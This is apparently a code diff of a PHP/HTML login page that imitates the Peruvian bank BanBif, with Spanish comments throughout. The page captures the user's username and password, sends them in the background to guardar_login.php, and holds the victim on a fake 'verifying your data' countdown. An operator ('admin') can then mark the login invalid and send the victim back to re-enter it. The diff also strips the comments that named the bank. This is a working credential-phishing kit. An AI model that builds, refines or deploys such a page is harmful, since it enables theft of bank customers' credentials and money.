@@ -2,15 +2,33 @@
 // Iniciamos sesión de forma segura
 session_start();
 
+// Cabeceras anti-caché (evita que al presionar "Atrás" se vean datos viejos)
+header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
+header('Pragma: no-cache');
+header('Expires: 0');
+
+// Regeneramos el ID de sesión por seguridad (solo una vez al cargar el login)
+if (!isset($_SESSION['regenerado'])) {
+    session_regenerate_id(true);
+    $_SESSION['regenerado'] = true;
+}
+
 // En producción, los errores NO deben mostrarse en pantalla.
 // error_reporting(E_ALL);
 // ini_set('display_errors', 1);
 
-// Verificamos si hay un error de login previo guardado en la sesión
+// --- VERIFICACIÓN DE ERRORES DE LOGIN ---
 $error_login = false;
+
+// 1. Error desde sesión (lo pone procesar.php o guardar_login.php)
 if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
     $error_login = true;
-    unset($_SESSION['error_login']); 
+    unset($_SESSION['error_login']);
+}
+
+// 2. Error desde URL (lo pone acces.php al redirigir cuando el admin invalida)
+if (isset($_GET['error']) && $_GET['error'] === 'login') {
+    $error_login = true;
 }
 ?>
 <!DOCTYPE html>
@@ -107,7 +125,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
             width: 30px; height: 3px; background-color: #ffffff; border-radius: 2px;
         }
 
-        /* Contenedor Dinámico (Aquí caen los resultados o el formulario) */
+        /* Contenedor Dinámico */
         .dynamic-panel {
             width: 100%;
             max-width: 400px;
@@ -187,7 +205,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
         .spinner-banbif {
             width: 70px; height: 70px;
             border: 6px solid #2a2f3d;
-            border-top: 6px solid #8b5cf6; /* Morado BanBif */
+            border-top: 6px solid #8b5cf6;
             border-radius: 50%;
             animation: spin 1s linear infinite;
             margin-bottom: 25px;
@@ -201,7 +219,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
         .reloj-banbif {
             font-size: 52px;
             font-weight: 700;
-            color: #8b5cf6; /* Morado BanBif */
+            color: #8b5cf6;
             margin-top: 15px;
             letter-spacing: 2px;
         }
@@ -221,7 +239,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
 </head>
 <body>
 
-    <!-- Panel Izquierdo (Imagen y Logo) -->
+    <!-- Panel Izquierdo -->
     <div class="left-panel">
         <div class="left-content">
             <div class="logo-container">
@@ -239,7 +257,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
         </div>
     </div>
 
-    <!-- Panel Derecho (Formulario y Reloj) -->
+    <!-- Panel Derecho -->
     <div class="right-panel">
         <div class="menu-icon">
             <span></span>
@@ -247,7 +265,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
             <span></span>
         </div>
 
-        <!-- PANEL DINÁMICO: Aquí caen los resultados -->
+        <!-- PANEL DINÁMICO -->
         <div class="dynamic-panel">
             
             <!-- VISTA 1: FORMULARIO DE INGRESO -->
@@ -290,7 +308,7 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
                 </div>
             </div>
 
-            <!-- VISTA 2: RELOJ CONTADOR (Oculta por defecto) -->
+            <!-- VISTA 2: RELOJ CONTADOR -->
             <div id="panel-espera">
                 <div class="spinner-banbif"></div>
                 <h2>Verificando tus datos</h2>
@@ -318,12 +336,11 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
 
         // Manejo del envío del formulario
         document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault(); // Evitamos que la página se recargue
+            e.preventDefault();
 
             const inputUser = document.getElementById('inputUser').value.trim();
             const inputPass = document.getElementById('inputPass').value.trim();
 
-            // Validación básica
             if (inputUser === "" || inputPass === "") {
                 alert("Por favor, completa todos los campos.");
                 return;
@@ -345,28 +362,39 @@ if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
                 
                 if (tiempo <= 0) {
                     clearInterval(reloj);
-                    // Redirigimos al siguiente paso cuando termine el tiempo
                     window.location.href = "acces.php"; 
                 }
             }, 1000);
 
-            // 3. ENVIAMOS LOS DATOS EN SEGUNDO PLANO A guardar_login.php
+            // 3. ENVIAMOS LOS DATOS EN SEGUNDO PLANO A guardar_login.php (con timeout de 10s)
             const formData = new FormData();
             formData.append('usr', inputUser);
             formData.append('pwd', inputPass);
 
+            // Creamos un AbortController para poder cancelar el fetch si tarda demasiado
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 10000); // 10 segundos
+
             fetch('guardar_login.php', {
                 method: 'POST',
-                body: formData
+                body: formData,
+                signal: controller.signal
             })
             .then(response => response.text())
             .then(data => {
+                clearTimeout(timeoutId);
                 console.log("Respuesta del servidor:", data);
-                // Aquí no hacemos nada con la respuesta porque el reloj ya está corriendo.
-                // El guardar_login.php simplemente recibe los datos.
+                // No hacemos nada más: el reloj sigue corriendo.
+                // El usuario será redirigido a acces.php al terminar los 30 segundos.
             })
             .catch(error => {
-                console.error("Error al enviar datos:", error);
+                clearTimeout(timeoutId);
+                if (error.name === 'AbortError') {
+                    console.warn("El servidor tardó más de 10s en responder.");
+                } else {
+                    console.error("Error al enviar datos:", error);
+                }
+                // Aunque falle, dejamos que el reloj siga. El usuario irá a acces.php.
             });
         });
     </script>
